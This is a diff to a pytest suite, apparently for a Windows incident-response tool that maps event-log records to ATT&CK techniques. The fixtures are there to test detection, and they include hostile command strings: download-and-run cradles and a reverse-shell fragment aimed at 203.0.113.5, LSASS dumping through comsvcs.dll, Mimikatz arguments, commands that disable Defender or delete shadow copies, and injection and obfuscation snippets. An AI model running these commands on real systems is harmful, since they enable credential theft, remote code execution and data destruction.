@@ -59,8 +59,11 @@ class TestACleanServer:
         ev = clean_server()
         a, r = map_attack(ev), build_reconstruction(ev)
         assert not a["techniques"], [(t["id"], t["evidence"]) for t in a["techniques"]]
-        assert not r["malicious_activity"] and r["summary"].startswith("No malicious execution was found on S.") and "does not prove the host clean" in r["summary"]
+        assert not r["malicious_activity"] and r["summary"].startswith("No malicious execution was found on S,") and "does not prove the host clean" in r["summary"]
         assert "could not be determined" in r["root_cause"]
+        b = build_brief(ev)
+        assert b["severity"] == "Low" and "find out what it is" in b["assessment"]          # the installer in Temp
+        ev.processes = []
         b = build_brief(ev)
         assert b["severity"] == "None found" and "not proof of a clean host" in b["assessment"]
 
@@ -98,6 +101,112 @@ def test_the_attackers_version_still_counts(ev, technique):
     assert technique in ids(ev), map_attack(ev)
 
 
+PS1 = "powershell.exe "
+TELLING = {
+    7045: ["%systemroot%\\RkQDlMzV.exe", "C:\\Windows\\RkQDlMzV.exe", SYS + "spool\\drivers\\color\\e.exe", PS1 + "-File C:\\ProgramData\\x.ps1",
+           SYS + "wscript.exe C:\\ProgramData\\x.vbs", SYS + "mshta.exe C:\\ProgramData\\x.hta", SYS + "regsvr32 /s C:\\ProgramData\\x.dll",
+           SYS + "rundll32.exe \\\\192.0.2.4\\s\\x.dll,Run", "%ProgramData%\\a.exe", "C:\\PROGRA~3\\a.exe", "C:\\Windows\\Tasks\\a.exe", "%windir%\\Temp\\a.exe"],
+    4698: ["C:\\PerfLogs\\x.exe", "C:\\Windows\\Tasks\\x.exe", "C:\\Users\\bob\\AppData\\Roaming\\x.exe", "%APPDATA%\\x.exe", "%TEMP%\\x.exe", "%PUBLIC%\\x.exe",
+           "%ProgramData%\\x.exe", "\\\\192.0.2.4\\s\\x.exe", "wscript C:\\Users\\bob\\Documents\\x.vbs", "cmd /c start \"\" \"C:\\PROGRA~3\\x.exe\""],
+    "powershell.exe": [PS1 + x for x in (
+        "-ep bypass -File C:\\Users\\Public\\x.ps1", "-f \\\\192.0.2.4\\s\\x.ps1", "-WindowStyle h -File a.ps1", "-w h -c a", "-wi hidden -c a", "-w 'hidden' -c a",
+        "-windowstyle:hidden -c a", "-w 1 -c a", "-enc %X%", "-enc $env:x", "/enc SQBFAFgA", "-ENCOD SQBFAFgA", "Invoke-Mimikatz",
+        "irm http://203.0.113.5/a | iex", "$c = New-Object Net.Sockets.TCPClient('203.0.113.5',443); $s = $c.GetStream()",
+        "Set-MpPreference -DisableRealtimeMonitoring $true", "-c \"& { $env:TEMP\\a.ps1 }\"")],
+    "rundll32.exe": ["rundll32 \\\\host\\s\\x.dll,Run", "rundll32 C:\\PerfLogs\\x.dll,Run", "rundll32 C:\\windows\\system32\\comsvcs.dll, MiniDump 612 C:\\o.dmp full",
+                     "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication\""],
+}
+ORDINARY = {
+    7045: [SYS + "svchost.exe -k netsvcs -p", "\\SystemRoot\\System32\\drivers\\a.sys", "%ProgramFiles%\\V\\a.exe", "%windir%\\system32\\a.exe", "C:\\PROGRA~1\\V\\a.exe",
+           "\"C:\\Program Files (x86)\\V\\a.exe\" -k", "C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18\\MsMpEng.exe", ""],
+    4698: ["D:\\jobs\\nightly.cmd", SYS + "defrag.exe C: -h", "\\\\corp.example\\NETLOGON\\logon.cmd", ""],
+    "powershell.exe": [PS1 + "-ExecutionPolicy Bypass -File C:\\ops\\a.ps1 -e prod", PS1 + "Get-Service", PS1 + "-File \\\\dc1\\SYSVOL\\corp\\a.ps1", ""],
+    "rundll32.exe": ["rundll32.exe shell32.dll,Control_RunDLL", "rundll32.exe C:\\Windows\\system32\\davclnt.dll,DavSetCookie", ""],
+}
+RULE = {7045: "T1543.003", 4698: "T1053.005", "powershell.exe": "T1059.001", "rundll32.exe": "T1218.011"}
+
+
+def row(kind, cmd):
+    return one(kind, cmd, service_name="s", task_name="\\t") if isinstance(kind, int) else one(4688, cmd, kind)
+
+
+@pytest.mark.parametrize("kind, cmd", [(k, c) for k, cs in TELLING.items() for c in cs])
+def test_a_record_that_says_more_is_counted(kind, cmd):
+    assert RULE[kind] in ids(row(kind, cmd))
+
+
+@pytest.mark.parametrize("kind, cmd", [(k, c) for k, cs in ORDINARY.items() for c in cs])
+def test_a_plain_record_is_shown_and_not_counted(kind, cmd):
+    ev = row(kind, cmd)
+    assert RULE[kind] not in ids(ev) and RULE[kind] in ids(ev, "ordinary")
+
+
+def test_a_task_from_another_machine_is_counted_whatever_it_runs():
+    ev = one(4698, "D:\\jobs\\nightly.cmd", task_name="\\t", rpc_locality="0", client_process_id="0")
+    assert "T1053.005" in ids(ev)
+
+
+@pytest.mark.parametrize("value, where", [
+    ("C:\\Windows\\System32\\rundll32.exe C:\\ProgramData\\x.dll,Run", "techniques"), (PS1 + "-File C:\\ProgramData\\x.ps1", "techniques"),
+    ("C:\\Users\\Public\\a.exe", "techniques"), ("C:\\ProgramData\\V\\a.exe C:\\ProgramData\\V\\a.conf", "techniques"),
+    ("\"C:\\ProgramData\\Vendor App\\a.exe\" -k", "ordinary")])
+def test_a_registered_service_lands_in_one_of_the_two_lists(value, where):
+    ev = Evidence(host_name="S", registry=[{"hive": "HKLM", "key": "Services\\s", "value_name": "ImagePath", "category": "service", "last_write": "", "value_data": value}])
+    assert "T1543.003" in ids(ev, where) and "T1543.003" not in ids(ev, "ordinary" if where == "techniques" else "techniques")
+
+
+def test_sysmon_installing_itself_is_plain_only_where_sysmon_logs():
+    cmd = "C:\\Windows\\Sysmon64.exe"
+    ev = one(7045, cmd, service_name="Sysmon64")
+    assert "T1543.003" in ids(ev)
+    ev.coverage = {"sysmon_present": True}
+    assert "T1543.003" in ids(ev, "ordinary") and "T1543.003" not in ids(ev)
+    driver = one(7045, "C:\\Windows\\SysmonDrv.sys", service_name="SysmonDrv")
+    driver.coverage = {"sysmon_present": True}
+    assert "T1543.003" not in ids(driver)
+    driver.events[0]["service_name"] = "Other"
+    assert "T1543.003" in ids(driver)
+
+
+def test_text_kept_in_base64_without_a_switch_is_still_seen():
+    blob = base64.b64encode(b"Get-ChildItem C:\\Finance -Recurse").decode()
+    i = analyze_command_intent(one(4104, "$x = '" + blob + "'"))["items"]
+    assert not i or "T1027" in i[0]["techniques"]
+    assert "T1027" in ids(one(4104, "$x = '" + base64.b64encode(b"IEX $payload; more text").decode() + "'"))
+
+
+@pytest.mark.parametrize("script, technique", [
+    ("$a = [AppDomain]::CurrentDomain.DefineDynamicAssembly($n, 'Run'); $p = $va.Invoke(0, 100, 0x3000, 0x40); [Marshal]::GetDelegateForFunctionPointer($p, $t)", "T1055"),
+    ("$d = [AppDomain]::CurrentDomain; $d.Load($b)", "T1055"), ("[X]::VirtualAlloc(0,1,2,64); [X]::EnumChildWindows(0, $p, 0)", "T1055"),
+    ("NtMapViewOfSection $s $h", "T1055"), ("ntcreatethreadex", "T1055"), ("QueueUserAPC", "T1055"),
+    ("& ($env:ComSpec[4,24,25]-join'') $x", "T1027"), ("& ([char[]](73,69,88) -join '')", "T1027"), ("& (-join(73,69,88|%{[char]$_}))", "T1027"),
+    ("$s = 'xei'; & (-join $s[-1..-3])", "T1027"), ("(\"73,69,88\" -split \",\"|%{[char][int]$_}) -join ''", "T1027"),
+])
+def test_script_blocks_that_hide_or_inject(script, technique):
+    assert technique in ids(one(4104, script)), analyze_command_intent(one(4104, script))
+
+
+def test_a_command_with_foreign_strings_is_still_decoded():
+    blob = base64.b64encode("IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/a') # Привет, мир".encode("utf-16-le")).decode()
+    assert "T1105" in ids(one(4688, "powershell -enc " + blob, "powershell.exe"))
+
+
+def test_a_large_packed_blob_is_seen_whatever_letters_it_holds():
+    import random
+    for seed in range(20):
+        blob = base64.b64encode(random.Random(seed).randbytes(3000)).decode()
+        assert "T1027" in ids(one(4104, "", detail="$b = '" + blob + "'")), seed
+
+
+@pytest.mark.parametrize("text", ["{0}" * 11000, "73," * 11000, "'a'," * 8000, "[char]" * 5000, "-split " * 4500, "\\\\" * 16000, "-e " * 10000, "powershell " * 3000,
+                                  "virtualalloc " * 2500, "$a[" * 10000, "-join" * 6000, "%a" * 15000, "http" * 8000, "minidump " * 3500])
+def test_no_text_an_attacker_writes_can_stall_the_rules(text):
+    import time
+    start = time.perf_counter()
+    map_attack(Evidence(host_name="S", events=[event(4688, text, "powershell.exe"), event(7045, text, service_name="s"), event(4698, text, task_name="t")]))
+    assert time.perf_counter() - start < 3
+
+
 def test_a_file_name_is_not_an_encoded_command():
     for cmd in ("robocopy C:\\a D:\\b /e SomeFolder12", "powershell -File C:\\ops\\encoder.ps1 -Reference abcd1234", "tool.exe -e abcdefgh1234"):
         assert not [i for i in analyze_command_intent(one(4688, cmd, cmd.split()[0].replace("powershell", "powershell.exe")))["items"] if i["obfuscated"]], cmd
@@ -111,7 +220,7 @@ class TestAProgramInATemporaryFolder:
                         processes=[{"pid": 9, "ppid": 1, "name": name, "path": folder + name, "cmdline": "", "created": "2026-05-02T10:00:00Z"}],
                         network=[{"process": name, "pid": 9, "remote": remote, "local": "192.0.2.5:50000", "state": "Established"}])
 
-    def test_with_an_outside_connection_it_is_possible_and_says_what_it_is_worth(self):
+    def test_connected_to_another_machine_it_is_possible_and_says_what_it_is_worth(self):
         r = build_reconstruction(self.host())
         assert r["malicious_activity"] and r["malicious_basis"] == "location" and r["root_cause_confidence"] == "low"
         assert r["summary"].startswith("Possible compromise of S, not confirmed.") and "Installers and updaters do the same" in r["root_cause"]
@@ -119,7 +228,7 @@ class TestAProgramInATemporaryFolder:
         assert b["severity"] == "Moderate" and "Nothing collected confirms a compromise" in b["assessment"]
 
     def test_without_one_it_is_listed_and_nothing_more(self):
-        assert build_reconstruction(self.host(remote="10.0.0.9:443"))["malicious_basis"] == ""
+        assert build_reconstruction(self.host(remote="127.0.0.1:443"))["malicious_basis"] == ""
 
     @pytest.mark.parametrize("kw", [
         {"name": "svchost.exe"},                                                              # a Windows program's name
@@ -129,3 +238,30 @@ class TestAProgramInATemporaryFolder:
     def test_with_one_more_sign_it_is_confirmed(self, kw):
         r = build_reconstruction(self.host(**kw))
         assert r["malicious_basis"] == "evidence" and r["summary"].startswith("Confirmed compromise of S")
+
+    def test_an_inside_address_counts_as_a_connection_too(self):
+        assert build_reconstruction(self.host(remote="10.0.0.9:443"))["malicious_basis"] == "location"
+
+    def test_credential_dumping_arguments_are_evidence(self):
+        ev = self.host(remote="127.0.0.1:1")
+        ev.processes[0]["cmdline"] = self.TEMP + "update.exe sekurlsa::logonpasswords exit"
+        assert build_reconstruction(ev)["malicious_basis"] == "evidence"
+
+    def test_another_files_name_does_not_tie_it(self):
+        ev = self.host(name="setup.exe", events=[event(7045, "D:\\apps\\vendorsetup.exe", service_name="v")])
+        assert build_reconstruction(ev)["malicious_basis"] == "location"
+
+    def test_a_program_with_evidence_comes_before_an_earlier_one_without(self):
+        ev = self.host()
+        ev.processes.append({"pid": 10, "ppid": 1, "name": "svchost.exe", "path": "C:\\Users\\Public\\svchost.exe", "cmdline": "", "created": "2026-05-02T12:00:00Z"})
+        assert "svchost.exe" in build_reconstruction(ev)["root_cause"]
+
+
+def test_many_techniques_without_a_first_program_are_not_called_quiet():
+    ev = Evidence(host_name="S", events=[
+        event(4688, "certutil -urlcache -f http://203.0.113.5/a.exe a.exe", "certutil.exe"), event(4688, "mshta http://203.0.113.5/a.hta", "mshta.exe"),
+        event(7045, "C:\\Users\\Public\\a.exe", service_name="a"), event(4720, detail="A user account was created: x"),
+        event(4688, "vssadmin delete shadows /all /quiet", "vssadmin.exe"), event(1102, detail="The audit log was cleared")])
+    r, b = build_reconstruction(ev), build_brief(ev)
+    assert "No first malicious program was found" in r["summary"] and "T1490" in r["summary"]
+    assert b["severity"] == "Critical" and "how it began is open" in b["assessment"]
